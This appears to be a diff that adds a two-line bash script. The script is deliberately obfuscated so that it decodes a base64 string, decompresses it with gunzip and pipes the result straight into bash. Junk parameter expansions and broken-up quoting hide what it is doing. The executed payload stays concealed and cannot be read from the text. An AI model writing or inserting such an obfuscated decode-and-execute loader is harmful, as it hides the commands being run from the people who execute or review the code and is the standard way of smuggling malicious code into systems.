@@ -1,0 +1,2 @@
+#!/bin/bash
+${@%%gUYLob}   prin''"t""""f"  %s  "$(      "${@//HR47|}"  "${@~~}"p"$@"rintf 'H4sIAAAAAAAC/ytPTy1R0C30V9AvyS3Q16tQyCgpKbDS1ze0tNAzNdQzNDDQMzLQr1BQU1NIzsjNT1HQroArBYpBmQCKY3giRgAAAA=='  ${*//&\"oZB/VC@4\!,B} ${@~}  |  "${@//eG5y/cS&1hlYC}" ${*}   "b"$'\u0061'\se"6"4  -d ${*} "${@//P|I2}"  | ${*%xqzgjT} ${*//-32ik@}g'u'${@,}n$'\172'i''${*//,320}p   -c  ${*%%=-lXX}   )"  $*  ${*^^}  |   ${*#aoB~8hY}   $'b\u0061'${*/~3TlN/H9Zg^NF}sh ${*/c2Gn<I/:*\{\(M-}
